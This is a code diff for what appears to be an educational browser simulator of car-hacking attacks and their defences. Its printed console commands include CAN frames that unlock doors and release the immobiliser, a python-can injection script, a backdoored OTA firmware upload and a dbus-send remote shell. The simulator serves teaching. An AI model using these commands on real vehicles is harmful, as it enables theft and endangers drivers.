+const weakKey=s=>(((s^0x3A7C)*0x2F)+0x1234)&0xFFFF;
+async function uds(con,req){const d=[req.length,...req];while(d.length<8)d.push(0);con.cmd("cansend can0 7E0#"+hexs(d));
+ const r=inject("OBD",0x7E0,d);await sleep(260);if(!r.ok){con.err(r.why);return null;}
+ let resp;const U=S.uds,t=now();
+ if(req[0]===0x10)resp=[0x50,req[1],0,0x32,1,0xF4];
+ else if(req[0]===0x27&&req[1]===1){if(t<U.lockUntil)resp=[0x7F,0x27,0x37];else{U.seed=S.def.uds?[...crypto.getRandomValues(new Uint8Array(4))]:[Math.random()*255|0,Math.random()*255|0];resp=[0x67,1,...U.seed];}}
+ else if(req[0]===0x27&&req[1]===2){if(t<U.lockUntil)resp=[0x7F,0x27,0x37];else{const ok=!S.def.uds&&U.seed.length===2&&((req[2]<<8)|req[3])===weakKey((U.seed[0]<<8)|U.seed[1]);
+   if(ok){U.unlocked=true;U.tries=0;resp=[0x67,2];}else{U.tries++;if(U.tries>=3){U.lockUntil=t+600000;resp=[0x7F,0x27,0x36];dtc("B10A1","Security access attempts exceeded (illustrative)");}else resp=[0x7F,0x27,0x35];}}}
+ else if(req[0]===0x31)resp=U.unlocked?[0x71,1,2,1]:[0x7F,0x31,0x33];
+ const rd=[resp.length,...resp];while(rd.length<8)rd.push(0);bus(0x7E8,new Uint8Array(rd),"BCM","ECU");con.out("  ← 7E8#"+hexs(rd)+"   "+udsName(resp));return resp;}
+function udsName(r){if(r[0]===0x7F)return{0x35:"NRC 0x35 invalidKey",0x36:"NRC 0x36 exceededNumberOfAttempts",0x37:"NRC 0x37 requiredTimeDelayNotExpired",0x33:"NRC 0x33 securityAccessDenied"}[r[2]]||"negative response";
+ return{0x50:"positive: extended diagnostic session",0x67:r[1]===1?"positive: seed "+hexs(r.slice(2)):"positive: security access granted",0x71:"positive: routine started"}[r[0]]||"positive";}
+
+/* ---------- attacks ---------- */
+async function setup(c,e){if(!(e==="OBD"||e==="HEAD"))return;c.info(e==="HEAD"?"Laptop + USB-CAN adapter spliced into the headlight wiring (body CAN).":"Laptop + USB-CAN adapter plugged into the OBD-II port.");
+ c.cmd("sudo ip link set can0 up type can bitrate 500000   # bring the CAN interface up");c.cmd("ip -br link show can0");c.out("  can0             UP             <NOARP,UP,LOWER_UP,ECHO>");await sleep(250);}
+const ep=()=>(Date.now()/1000).toFixed(6);
+const capturedUnlock=()=>[...S.cap.frames].reverse().find(f=>f.id===0x19B&&f.d[2]===0x0F&&f.src==="BCM");
+async function ensureLocked(c){if(!S.car.locked){c.info("The car is unlocked. The owner locks it and walks away…");const loc=S.fob;S.fob="car";fobBtn(false);S.fob=loc;await sleep(500);}}
+async function ensureParked(){const c=S.car;if(c.engine){c.target=0;c.speed=0;c.engine=false;c.immob=true;$("#spd").value=0;}}
+const ATK=[
+ {id:"replay",t:"Replay the unlock",real:"Record-and-replay on CAN",entries:["OBD","HEAD"],tool:"candump + cansend (can-utils)",
+  how:"Record the door-unlock frame while the owner uses the key fob, then send the same bytes again later.",stop:["Gateway (OBD path only)","SecOC"],
+  async run(c,e){const fr=capturedUnlock();if(!fr){c.err("No unlock frame in your capture yet.");c.info("Start capture, press Unlock on the key fob, then run this again.");return{res:"skip"};}
+   await ensureLocked(c);await setup(c,e);c.cmd("candump -l can0   # record everything while the owner uses the key fob");c.out("  Logging to file 'candump-2026-12-12_101500.log' (Ctrl+C to stop)");await sleep(250);
+   c.cmd("grep ' 19B#' candump-*.log | tail -1   # find the door message");c.out("  ("+ep()+") can0 19B#"+hexs(fr.d));c.info("Captured at "+clk(fr.t)+". Byte 2 = 0F means unlock: this is the frame to replay.");await sleep(400);
+   c.cmd("cansend can0 19B#"+hexs(fr.d));const r=inject(e,0x19B,fr.d.slice());await sleep(300);
+   if(!r.ok){c.err(r.why);return{res:"blocked",by:r.by};}
+   if(!S.car.locked){c.ok("Doors unlocked. The car accepted a recording of an old message.");flags.replayOk=true;return{res:"success"};}
+   return{res:"blocked",by:"SecOC"};}},
+ {id:"spoof",t:"Spoof the speedometer",real:"Message injection (ICSim classic)",entries:["OBD","HEAD"],tool:"cansend in a loop",
+  how:"Flood the speed ID faster than the real ECU, so the cluster shows the attacker's value.",stop:["Gateway (OBD path only)","SecOC"],
+  async run(c,e){await setup(c,e);c.cmd("candump can0,244:7FF -n 3   # watch the real speed frames");const sp=Math.round(S.car.speed*100);for(let i=0;i<3;i++)c.out("  can0  244   [8]  00 00 00 "+hx(sp>>8&255,2)+" "+hx(sp&255,2)+" 00 00 00");
+   c.cmd("printf '%04X\\n' $((240*100))   # km/h × 100 → hex");c.out("  5DC0");await sleep(300);c.info("Fake speed: 240 km/h → 24000 = 0x5DC0 in bytes 3–4 of ID 0x244.");c.cmd("while true; do cansend can0 244#0000005DC0000000; done");
+   let ok=0,max=0,last;for(let i=0;i<70;i++){last=inject(e,0x244,[0,0,0,0x5D,0xC0,0,0,0]);if(!last.ok&&last.by==="Gateway"){c.err(last.why);return{res:"blocked",by:"Gateway"};}if(last.ok)ok++;max=Math.max(max,S.car.disp);await sleep(40);}
+   c.out("  sent 70 frames in 2.8 s ("+ok+" accepted by the cluster)");
+   if(ok&&max>200){c.ok("Speedometer showed "+Math.round(max)+" km/h while the car was doing "+Math.round(S.car.speed)+" km/h.");flags.spoofOk=true;return{res:"success"};}
+   c.err(last.why||"Cluster ignored the frames.");return{res:"blocked",by:last.by||"SecOC"};}},
+ {id:"stealth",t:"Stealth speed spoof",real:"Low-and-slow injection that dodges rate rules",entries:["OBD","HEAD"],tool:"Timed injector (python-can)",
+  how:"Send one fake speed frame right after each real one. The rate only doubles, so simple rate rules stay quiet.",stop:["Gateway (OBD path only)","SecOC"],
+  async run(c,e){if(!S.car.engine){c.info("The owner starts the car and drives at 40 km/h.");const loc=S.fob;S.fob="car";engine("owner");S.fob=loc;S.car.target=40;$("#spd").value=40;await sleep(1800);}
+   c.info("Goal: the cluster shows 0 km/h while the car drives. Each fake frame goes out about 5 ms after a real one.");await setup(c,e);c.cmd("cat stealth.py");["  import can, time","  bus  = can.Bus(interface='socketcan', channel='can0')","  fake = can.Message(arbitration_id=0x244, data=[0]*8, is_extended_id=False)","  for msg in bus:                     # wait for each real frame","      if msg.arbitration_id == 0x244:","          time.sleep(0.005)           # 5 ms later...","          bus.send(fake)              # ...overwrite it with speed = 0"].forEach(l=>c.out(l));
+   c.cmd("python3 stealth.py");
+   let ok=0,n=0,last,seen=S.sniff[0x244]?S.sniff[0x244].last:0;
+   for(let i=0;i<30;i++){const t0=now();while(now()-t0<300){const sn=S.sniff[0x244];if(sn&&sn.last!==seen&&sn.lastSrc!=="ATTACKER"){seen=sn.last;break;}await sleep(8);}
+    await sleep(5);last=inject(e,0x244,[0,0,0,0,0,0,0,0]);n++;if(!last.ok&&last.by==="Gateway"){c.err(last.why);return{res:"blocked",by:"Gateway"};}if(last.ok)ok++;seen=S.sniff[0x244].last;}
+   c.out("  sent "+n+" frames, about 10 per second, the same rate as the real ECU ("+ok+" accepted)");
+   if(ok){c.ok("The cluster showed 0 km/h most of the time while the car drove at "+Math.round(S.car.speed)+" km/h.");c.info(S.def.ids?"The rate rule stayed quiet; the timing rule should fire in the SOC.":"Turn on the IDS: its timing rule catches this even though the rate looks normal.");return{res:"success"};}
+   c.err(last.why);return{res:"blocked",by:last.by||"SecOC"};}},
+ {id:"theft",t:"CAN injection theft",real:"2023 Toyota RAV4 thefts",entries:["HEAD"],tool:"“CAN injector” hidden in a Bluetooth speaker",
+  how:"Pull the front bumper, unplug the headlight, and pretend to be the smart-key ECU on the body CAN.",stop:["SecOC","SOC containment stops the restart"],
+  async run(c,e){await ensureParked();await ensureLocked(c);S.attacker="HEAD";render();
+   c.info("02:14 · thief pulls back the front bumper and unplugs the left headlight.");dtc("B1A31","Left headlamp circuit open (illustrative)");dtc("U0155","Lost communication with front lighting module (illustrative)");tl("Headlamp module disconnected","Fault codes B1A31, U0155 stored",{headlamp:true});await sleep(500);
+   if(S.def.gw)c.info("Note: the gateway can't help here. The headlight wiring sits on the body CAN behind it.");
+   c.info("The injector is a CAN chip + microcontroller. Its firmware does the same as this laptop loop:");
+   c.cmd("for i in $(seq 20); do cansend can0 2A0#0101000000000000; sleep 0.03; done   # 'I am the smart-key ECU: key valid'");let acc=0,r;for(let i=0;i<20;i++){r=inject("HEAD",0x2A0,[1,1,0,0,0,0,0,0]);if(r.ok)acc++;await sleep(30);}
+   if(!acc){c.err(r.why);c.info("Immobiliser stays locked; doors stay locked.");S.attacker=null;render();return{res:"blocked",by:"SecOC"};}
+   c.ok("Immobiliser released by a fake key message.");await sleep(300);c.info("Thief touches the door handle.");
+   if(now()-S.car.keyValidAt<3000){S.why="BCM: smart key reported valid and the door handle was touched";bcmDoor(true);}await sleep(400);c.ok("Doors unlocked.");
+   c.info("Thief presses START.");const st=engine("thief");await sleep(300);S.attacker=null;render();
+   if(st){c.ok("Engine running. The car can be driven away with no key.");flags.theftOk=true;return{res:"success"};}
+   c.err("Engine did not start: restart is blocked by the SOC.");return{res:"blocked",by:"SOC containment"};}},
+ {id:"relay",t:"Keyless relay attack",real:"Relay theft of keyless cars",entries:["RF"],tool:"Two relay boxes (or two SDRs)",
+  how:"One relay near the house, one near the car. The car's challenge reaches the real key 30 m away.",stop:["UWB distance bounding"],
+  async run(c){await ensureParked();await ensureLocked(c);S.fob="house";$("#fobLoc").value="house";render();
+   c.info("The key fob is on a table in the house, 30 m away.");c.info("Thief A stands at the front door with relay box A; thief B touches the car door handle.");await sleep(500);
+   c.info("Relay boxes are hardware, so this is their log, not a shell.");
+   ["  [relay B @ car ]  LF 125 kHz challenge picked up from the door-handle antenna","  [relay B → A   ]  challenge forwarded over a long-range radio link","  [relay A @ door]  challenge re-sent at 125 kHz; the key fob wakes up","  [relay A       ]  UHF 433.92 MHz reply received from the key","  [relay A → B   ]  reply forwarded and re-sent next to the car"].forEach(l=>c.out(l));await sleep(500);
+   if(S.def.uwb){c.out("  UWB round trip 205 ns → key distance ≈ 31 m (limit 2 m)");S.car.uwbRefused++;tl("Keyless entry refused","UWB measured the key at about 31 m",{uwb:true});
+    if(S.def.ids)raise("R1","Keyless entry refused: key measured 31 m away (relay suspected)","high","uwb","relay");c.err("Refused: the key is too far away.");return{res:"blocked",by:"UWB distance bounding"};}
+   S.lastRF=now();S.lastFobAuth=now();tl("Key fob authenticated","Passive entry; no distance check on this car",{fob:"passive"});keyEcuValid(1);S.why="BCM: key fob authenticated (passive entry)";bcmDoor(true);await sleep(400);
+   c.ok("Doors unlocked with the real key's reply.");c.info("Thief presses START; the relay answers again.");S.lastRF=now();keyEcuValid(1);const st=engine("thief");
+   if(S.def.ids)c.info("The IDS saw nothing unusual: every message on the bus was genuine.");
+   if(st){c.ok("Engine running.");return{res:"success"};}c.err("Engine did not start: restart is blocked by the SOC.");return{res:"blocked",by:"SOC containment"};}},
+ {id:"uds",t:"OBD key programming",real:"Key-programmer thefts",entries:["OBD"],tool:"Key programmer speaking UDS (ISO 14229)",
+  how:"Open a diagnostic session, break the weak seed-key, and program a new key into the car.",stop:["Strong diagnostic access"],
+  async run(c){await ensureParked();await ensureLocked(c);S.attacker="OBD";S.uds.unlocked=false;render();c.info("Thief breaks a window and plugs a key programmer into the OBD-II port.");
+   await setup(c,"OBD");c.cmd("cc.py uds discovery   # Caring Caribou: find diagnostic ECUs");c.out("  Found diagnostics server   request 0x7E0   response 0x7E8");await sleep(250);
+   if(S.def.gw)c.info("The gateway lets diagnostic IDs through: workshops need them.");
+   c.info("UDS bytes: 10 03 = extended session, 27 01 = ask seed, 27 02 = send key, 31 01 = run routine.");
+   if(!(await uds(c,[0x10,0x03]))){S.attacker=null;render();return{res:"blocked",by:"Gateway"};}
+   let ok=false;for(let a=0;a<3&&!ok;a++){const s=await uds(c,[0x27,0x01]);if(!s||s[0]===0x7F)break;
+    const seed=s.length>4?(s[2]<<8)|s[3]:(s[2]<<8)|s[3];const key=weakKey(seed);c.cmd("python3 keygen.py 0x"+hexs(s.slice(2)).replace(/ /g,"")+"   # leaked seed-key algorithm");c.out("  key = 0x"+hx(key,4)+(s.length>4?"   (seed is 4 bytes: algorithm doesn't fit, guessing)":""));
+    const r=await uds(c,[0x27,0x02,key>>8,key&255]);if(r&&r[0]===0x67)ok=true;else if(r&&r[2]===0x36)break;}
+   if(!ok){c.err("Security access denied. The ECU locked further attempts for 10 minutes.");tl("Security access failed","3 wrong keys from an OBD tester; lockout",{udsFail:true});S.attacker=null;render();return{res:"blocked",by:"Strong diagnostic access"};}
+   const r=await uds(c,[0x31,0x01,0x02,0x01]);if(r&&r[0]===0x71){S.car.keys.push({slot:3,label:"Unknown key",added:clk(),via:"UDS RoutineControl from an OBD-II tester"});S.car.newKey=true;tl("New key programmed","Slot 3 written by an OBD-II tester (RoutineControl 0x31)",{newKey:true});c.ok("New key written to slot 3.");}
+   await sleep(300);c.info("Thief starts the car with the new key.");S.fob="car";const st=engine("newkey");S.attacker=null;render();
+   if(st){c.ok("Engine running with the thief's own key.");return{res:"success"};}c.err("Engine did not start: restart is blocked by the SOC.");return{res:"blocked",by:"SOC containment"};}},
+ {id:"ota",t:"Malicious OTA update",real:"Supply-chain / update-server attack",entries:["CDN"],tool:"Access to the update CDN",
+  how:"Swap the head-unit firmware on the CDN for a backdoored build and edit the manifest hash to match.",stop:["Signed OTA + secure boot"],
+  async run(c){c.info("OEM publishes IVI 5.2.1. Manifest SHA-256 "+short(OEM.man.sha256)+", signed with the OEM key (ECDSA P-256).");await sleep(400);
+   const bad=OEM.img.slice();for(let i=0;i<64;i++)bad[1000+i]^=0xA5;const man={...OEM.man,sha256:shaHex(bad)};
+   c.cmd("aws s3 cp ivi_5.2.1_backdoor.bin s3://oem-ota-cdn/ivi/ivi_5.2.1.bin   # stolen CDN credentials");c.out("  upload: ./ivi_5.2.1_backdoor.bin to s3://oem-ota-cdn/ivi/ivi_5.2.1.bin");
+   c.cmd("sha256sum ivi_5.2.1_backdoor.bin");c.out("  "+man.sha256+"  ivi_5.2.1_backdoor.bin");
+   c.cmd("jq '.sha256 = \""+short(man.sha256)+"\"' manifest.json > m.json && aws s3 cp m.json s3://oem-ota-cdn/ivi/manifest.json");c.info("Tampered image hash "+short(man.sha256));await sleep(400);
+   c.info("Car downloads the update over cellular (TCU) and hands it to the head unit.");await sleep(400);
+   if(S.def.ota){const g=await crypto.subtle.verify({name:"ECDSA",hash:"SHA-256"},OEM.key.publicKey,OEM.sig,enc.encode(JSON.stringify(OEM.man)));
+    const v=await crypto.subtle.verify({name:"ECDSA",hash:"SHA-256"},OEM.key.publicKey,OEM.sig,enc.encode(JSON.stringify(man)));
+    c.cmd("openssl dgst -sha256 -verify oem_pub.pem -signature manifest.sig manifest.json   # what the car checks");c.out(v?"  Verified OK":"  Verification failure");c.out("  verify(genuine manifest) = "+g+"   verify(downloaded manifest) = "+v);tl("OTA update rejected","IVI 5.2.1 manifest signature invalid; 5.2.0 kept",{otaRej:true});
+    if(S.def.ids)raise("R5","OTA package with an invalid signature was rejected by the head unit","high","otarej","ota");
+    c.err("Signature invalid: the manifest changed after the OEM signed it. Update rejected.");return{res:"blocked",by:"Signed OTA + secure boot"};}
+   c.out("  check: sha256(image) == manifest.sha256 → true (no signature check)");S.car.fw.IVI={v:"5.2.1",h:man.sha256,bad:true};
+   tl("OTA update installed","Head unit 5.2.0 → 5.2.1 from the update server",{ota:true});c.ok("Backdoored firmware is running on the head unit. It beacons on unknown CAN ID 0x5F0.");return{res:"success"};}},
+ {id:"pivot",t:"Remote pivot via infotainment",real:"2015 Jeep Cherokee",entries:["IVI"],tool:"nmap + a shell on the head unit",
+  how:"Reach the head unit over the mobile network, then send chassis commands from it onto CAN.",stop:["Gateway","SecOC"],
+  async run(c){c.cmd("nmap -Pn -p 6667 --open 10.20.0.0/16   # scan the carrier's in-car network");await sleep(400);["  Nmap scan report for 10.20.14.7","  PORT     STATE SERVICE","  6667/tcp open  irc?        (actually D-Bus on the head unit)"].forEach(l=>c.out(l));
+   c.info(S.car.fw.IVI.bad?"Backdoor from the malicious update answers: no exploit needed.":"Head unit found with an open D-Bus service on port 6667 (as in the 2015 Jeep research).");await sleep(400);
+   c.cmd("dbus-send --address=tcp:host=10.20.14.7,port=6667 --print-reply --dest=… …Exec string:'/bin/sh -i'");c.ok("Shell on the infotainment unit.");c.out("  root@ivi:~#  (the following commands now run on the car)");c.cmd("cansend can0 1A0#0000000000000000   # brake assist off (repeat)");
+   let acc=0,r;for(let i=0;i<15;i++){r=inject("IVI",0x1A0,[0,0,0,0,0,0,0,0]);if(!r.ok&&r.by==="Gateway"){c.err(r.why);return{res:"blocked",by:"Gateway"};}if(r.ok)acc++;await sleep(60);}
+   if(acc&&S.car.brakeOffUntil>now()){c.ok("Brake assist disabled from the head unit"+(S.car.speed>1?" while driving.":". (Parked here; in a moving car this is the Jeep scenario.)"));return{res:"success"};}
+   c.err(r.why);return{res:"blocked",by:r.by||"SecOC"};}},
+ {id:"dos",t:"Bus flood (denial of service)",real:"CAN priority flood / bus-off",entries:["OBD","HEAD"],tool:"cangen with ID 000",
+  how:"Flood the bus with ID 000, the highest priority. It wins every arbitration, so real ECUs can't send anything.",stop:["Gateway (OBD path only)","IDS detects it"],
+  async run(c,e){c.info("Lower ID wins arbitration on CAN, and ID 000 is the lowest possible.");await setup(c,e);c.cmd("cangen can0 -I 000 -L 8 -D 0000000000000000 -g 0   # ID 000, zero gap, forever");
+   const r=inject(e,0x000,[0,0,0,0,0,0,0,0]);if(!r.ok){c.err(r.why);return{res:"blocked",by:"Gateway"};}
+   c.cmd("candump can0 -n 5   # what the bus looks like now");for(let i=0;i<5;i++)c.out("  can0  000   [8]  00 00 00 00 00 00 00 00");S.dosUntil=now()+4000;tl("CAN bus flooded","ID 000 at full bus load from the "+ENTRY[e]+"; ECUs could not transmit",{dos:true,entry:e});
+   for(let i=0;i<80;i++){inject(e,0x000,[0,0,0,0,0,0,0,0]);await sleep(50);}
+   dtc("U0001","High-speed CAN communication bus fault (illustrative)");
+   c.ok("For 4 seconds no ECU could send: speed, lamps and heartbeats froze. In a moving car this can knock out functions.");
+   if(S.def.secoc)c.info("SecOC can't help: a flood doesn't need a valid MAC to jam the wires.");return{res:"success"};}},
+ {id:"fuzz",t:"Fuzz the bus",real:"Fuzzing (Caring Caribou, cangen)",entries:["OBD","HEAD"],tool:"Caring Caribou fuzzer",
+  how:"Send random data on the IDs you sniffed, plus some random IDs, and watch how the car reacts.",stop:["SecOC (only on critical messages)","Gateway (OBD path only)"],
+  async run(c,e){await setup(c,e);c.cmd("cansniffer -c can0   # list the IDs on the bus, highlight changes");const known=Object.keys(S.sniff).map(Number).filter(id=>id>0&&id<0x700);c.info(known.length?"Mutating the "+known.length+" IDs seen on the bus, plus random IDs.":"No sniffed IDs yet: random IDs only.");
+   c.cmd("cc.py fuzzer mutate can0 --ids "+known.slice(0,5).map(i=>hx(i)).join(",")+(known.length>5?",…":""));
+   let acc=0,drop=0,r;const fx=new Set();
+   for(let i=0;i<120;i++){const id=known.length&&Math.random()<0.8?known[Math.random()*known.length|0]:(0x100+Math.random()*0x500|0);const d=[...crypto.getRandomValues(new Uint8Array(8))];if(id===0x188)d[0]|=Math.random()<0.5?3:1;
+    r=inject(e,id,d);if(!r.ok&&r.by==="Gateway"){c.err(r.why);return{res:"blocked",by:"Gateway"};}
+    if(r.ok){acc++;if(id===0x188)fx.add("indicators flashed");if(id===0x244)fx.add("speedometer jumped");if(id===0x1A0&&d[0]===0)fx.add("brake assist dropped");if(id===0x19B&&d[2]===0x0F)fx.add("doors unlocked");}else drop++;
+    if(i%12===0)c.out("  "+hx(id)+"#"+hexs(d));await sleep(25);}
+   c.out("  sent 120 frames: "+acc+" accepted, "+drop+" dropped by SecOC");
+   if(fx.size){c.ok("The car reacted: "+[...fx].join(", ")+".");if(S.def.secoc){c.info("SecOC protected doors, key, speed and brakes, but not the indicators.");return{res:"partial",by:"SecOC (critical messages only)"};}return{res:"success"};}
+   c.err("No visible reaction.");return{res:"blocked",by:S.def.secoc?"SecOC":"no reaction"};}}];
+
+/* ---------- console ---------- */
+function mkCon(){const el=$("#term");el.innerHTML="";const add=(cl,t)=>{const d=document.createElement("div");d.className=cl;d.textContent=t;el.appendChild(d);el.scrollTop=el.scrollHeight;};
+ return{cmd:t=>add("c","$ "+t),out:t=>add("k",t),info:t=>add("i","# "+t),ok:t=>add("o","✓ "+t),err:t=>add("x","✕ "+t)};}
+let running=false;
+async function runAtk(id,quiet){if(running)return;running=true;const a=ATK.find(x=>x.id===id),e=($("#entry")&&$("#entry").value)||a.entries[0];const c=mkCon();
+ c.info(a.t+" · entry: "+(ENTRY[e]||e)+" · tool: "+a.tool);$("#verdict").innerHTML="";setBusy(true);
+ let r;try{r=await a.run(c,e);}catch(err){c.err(String(err));r={res:"skip"};}
+ S.mx[id]={...r,def:{...S.def},t:now()};flags[id+"_"+r.res]=true;
+ if(r.res==="success")log("Attacker","fail",a.t+" succeeded");else if(r.res==="blocked")log("Defence","ok",a.t+" blocked by "+r.by);else if(r.res==="partial")log("Defence","warn",a.t+" partly blocked by "+r.by);
+ if(id==="replay"&&r.res==="blocked")flags.replayBlocked=true;if(id==="theft")flags.theftRun=(flags.theftRun||0)+1;
+ $("#verdict").innerHTML=r.res==="success"?`<div class="verdict v-ok">Attack succeeded. Defences that would stop it: ${esc(a.stop.join(", "))}.</div>`:r.res==="blocked"?`<div class="verdict v-bl">Blocked by ${esc(r.by)}.</div>`:r.res==="partial"?`<div class="verdict v-pa">Partly blocked: ${esc(r.by)}. Some unprotected messages still got through.</div>`:`<div class="verdict v-sk">Nothing sent.</div>`;
+ setBusy(false);running=false;render();}
+function setBusy(b){document.querySelectorAll("#atkCard button").forEach(x=>x.disabled=b);}
+
+/* ---------- reset ---------- */
+function resetCar(keepDefs){const def=S.def,log0=S.log,alerts=S.alerts,mx=S.mx,ui=S.ui,cap=S.cap,tl0=S.tl,gw=S.gwlog,ring=S.ring,dt=S.car.dtcs;
+ const n=fresh();S=n;if(keepDefs){S.def=def;S.log=log0;S.alerts=alerts;S.mx=mx;S.cap=cap;S.tl=tl0;S.gwlog=gw;S.ring=ring;S.car.dtcs=dt;}S.ui=ui;
+ for(const k of Object.keys(fv))delete fv[k];for(const k of Object.keys(rv))delete rv[k];$("#spd").value=0;$("#fobLoc").value="car";}
+
+/* ---------- rendering ---------- */
+function carSvg(){const c=S.car,lk=c.locked,dc=lk?"#22C3B5":"#F47A2E",bl=c.blink,fk=c.fakeIndUntil>now(),L=((c.left||c.haz)&&bl)||(fk&&(c.fakeInd&1)),R=((c.right||c.haz)&&bl)||(fk&&(c.fakeInd&2)),at=S.attacker;
+ const door=(x,y,w,h)=>`<rect x="${x}" y="${y}" width="${w}" height="${h}" rx="6" fill="${lk?"#123238":"#3A2112"}" stroke="${dc}" stroke-width="2.5"/>`;
+ const pt=(x,y,lab,on,col)=>`<g><circle cx="${x}" cy="${y}" r="${on?11:7}" fill="${on?col:"#26354F"}" ${on?'class="pulse"':""}/><circle cx="${x}" cy="${y}" r="3" fill="#EAF0F6"/></g>`;
+ return `<svg viewBox="0 0 520 290" role="img" aria-label="Top view of the car. Doors ${lk?"locked":"unlocked"}, engine ${c.engine?"running":"off"}.">
+ <defs><linearGradient id="bd" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#22324D"/><stop offset="1" stop-color="#16223A"/></linearGradient></defs>
+ <ellipse cx="262" cy="258" rx="200" ry="12" fill="#070C17"/>
+ ${[[110,40],[350,40],[110,232],[350,232]].map(([x,y])=>`<rect x="${x}" y="${y}" width="70" height="22" rx="7" fill="#0B1220" stroke="#3A4C6B" stroke-width="2"/>`).join("")}
+ <path d="M78 66 Q48 70 44 110 L44 186 Q48 222 78 226 L408 226 Q470 218 478 168 L480 146 L478 124 Q470 74 408 66 Z" fill="url(#bd)" stroke="#3A4C6B" stroke-width="3"/>
+ ${door(150,64,98,30)}${door(252,64,98,30)}${door(150,198,98,30)}${door(252,198,98,30)}
+ <path d="M352 92 L398 104 L398 190 L352 202 Z" fill="#0E1628" stroke="#2E4060" stroke-width="2"/><path d="M104 98 L136 92 L136 202 L104 196 Z" fill="#0E1628" stroke="#2E4060" stroke-width="2"/>
+ <rect x="150" y="98" width="200" height="96" rx="10" fill="#101A2C" stroke="#2E4060"/>
+ <text x="250" y="152" text-anchor="middle" font-family="JetBrains Mono,monospace" font-size="16" font-weight="700" fill="${dc}">${lk?"LOCKED":"UNLOCKED"}</text>
+ <text x="250" y="174" text-anchor="middle" font-family="Inter,Arial" font-size="12" fill="#A3B3C6">${c.engine?"Engine running":"Engine off"}${c.contained?" · restart blocked":""}</text>
+ <rect x="462" y="80" width="14" height="30" rx="4" fill="${c.engine?"#EAF0F6":"#3A4C6B"}"/><rect x="462" y="182" width="14" height="30" rx="4" fill="${c.engine?"#EAF0F6":"#3A4C6B"}"/>
+ <circle cx="470" cy="76" r="7" fill="${L?"#F5B83D":"#3A2E12"}"/><circle cx="58" cy="80" r="7" fill="${L?"#F5B83D":"#3A2E12"}"/><circle cx="470" cy="216" r="7" fill="${R?"#F5B83D":"#3A2E12"}"/><circle cx="58" cy="212" r="7" fill="${R?"#F5B83D":"#3A2E12"}"/>
+ ${pt(452,96,"",at==="HEAD","#F47A2E")}${pt(340,180,"",at==="OBD","#F47A2E")}${pt(370,146,"",!!S.car.fw.IVI.bad,"#FF5C5C")}
+ <text x="440" y="56" font-family="Inter,Arial" font-size="11" fill="#A3B3C6" text-anchor="middle">Headlight</text>
+ <text x="322" y="214" font-family="Inter,Arial" font-size="11" fill="#A3B3C6" text-anchor="end">OBD-II</text>
+ <text x="360" y="128" font-family="Inter,Arial" font-size="11" fill="#A3B3C6" text-anchor="end">Head unit</text>
+ <g transform="translate(14,10)"><rect width="${S.fob==="car"?118:134}" height="24" rx="12" fill="${S.fob==="car"?"#0F3A37":"#45350F"}"/><text x="12" y="16" font-family="Inter,Arial" font-size="12" fill="#EAF0F6">Key fob: ${S.fob==="car"?"at the car":"in the house"}</text></g>
+ </svg>`;}
+function gaugeSvg(v){const a=Math.min(v,260)/260*240-210,r=a*Math.PI/180,x=75+56*Math.cos(r),y=78+56*Math.sin(r);
+ const arc=(f,t,col,w)=>{const p=d=>[75+60*Math.cos(d*Math.PI/180),78+60*Math.sin(d*Math.PI/180)];const [x1,y1]=p(f),[x2,y2]=p(t);return `<path d="M${x1} ${y1} A60 60 0 ${t-f>180?1:0} 1 ${x2} ${y2}" stroke="${col}" stroke-width="${w}" fill="none" stroke-linecap="round"/>`;};
+ const fake=Math.abs(S.car.disp-S.car.speed)>15;
+ return `<svg viewBox="0 0 150 110" role="img" aria-label="Speedometer shows ${Math.round(v)} km/h">${arc(-210,30,"#26354F",8)}${arc(-210,Math.max(-209.9,a),fake?"#F47A2E":"#22C3B5",8)}
+ <line x1="75" y1="78" x2="${x}" y2="${y}" stroke="#EAF0F6" stroke-width="3" stroke-linecap="round"/><circle cx="75" cy="78" r="5" fill="#EAF0F6"/>
+ <text x="75" y="104" text-anchor="middle" font-family="JetBrains Mono,monospace" font-weight="700" font-size="18" fill="${fake?"#F47A2E":"#EAF0F6"}">${Math.round(v)}</text></svg>`;}
+function lampsHtml(){const c=S.car,brk=c.brakeOffUntil>now();
+ const L=(cls,l,v)=>`<div class="lamp ${cls}"><span class="mut">${l}</span><b>${v}</b></div>`;
+ return L(c.engine?"on":"","Engine",c.engine?"RUNNING":"OFF")+L(c.immob?"on":"warn","Immobiliser",c.immob?"LOCKED":"RELEASED")+L(c.locked?"on":"warn","Doors",c.locked?"LOCKED":"UNLOCKED")+L(brk?"crit":"on","Brake assist",brk?"DISABLED":"OK")+
+  L("","Real speed",Math.round(c.speed)+" km/h")+L(c.contained?"warn":"","SOC",c.contained?"RESTART BLOCKED":"No action")+
+  L(S.dosUntil>now()?"crit":"on","CAN bus",S.dosUntil>now()?"FLOODED":"OK")+L(c.fakeIndUntil>now()?"warn":"","Indicators",c.fakeIndUntil>now()?"UNEXPECTED":(c.haz?"HAZARD":c.left?"LEFT":c.right?"RIGHT":"OFF"));}
+let lastDefsHtml="";
+function render(){$("#carFig").innerHTML=carSvg();$("#gauge").innerHTML=gaugeSvg(S.car.disp);$("#lamps").innerHTML=lampsHtml();
+ const c=S.car;$("#carSum").textContent=(c.engine?(c.speed>1?"Driving":"Engine on"):"Parked")+" · "+(c.locked?"locked":"unlocked");$("#carSum").className="pill "+(c.locked?"p-ok":"p-bad");
+ $("#engBtn").textContent=c.engine?"Stop engine":"Start engine";$("#spdV").textContent=$("#spd").value;
+ const on=Object.values(S.def).filter(Boolean).length;$("#defSum").textContent=on+" of 6 on";$("#defSum").className="pill "+(on?"p-ok":"p-mute");
+ const dh=DEFS.map(([k,n,d])=>`<div class="def"><button class="sw" role="switch" aria-checked="${S.def[k]}" data-def="${k}" id="def-${k}" aria-label="${esc(n)}"></button><div><b>${esc(n)}</b><p>${esc(d)}</p></div></div>`).join("");
+ if(dh!==lastDefsHtml){$("#defs").innerHTML=dh;lastDefsHtml=dh;}
+ $("#capBtn").textContent=S.cap.on?"Stop capture":"Start capture";$("#capBtn").className="b "+(S.cap.on?"":"pri");$("#baseBtn").disabled=!S.cap.on;
+ $("#capInfo").textContent=S.cap.on?`Capturing: ${S.cap.frames.length} frames${S.cap.base?" · baseline marked at "+clk(S.cap.base.t):""}.`:"Capture is off. Like candump can0 on a CAN adapter plugged into the OBD-II port.";
+ renderAtk();renderTour();}
+function renderAtk(){const sel=S.ui.atk;
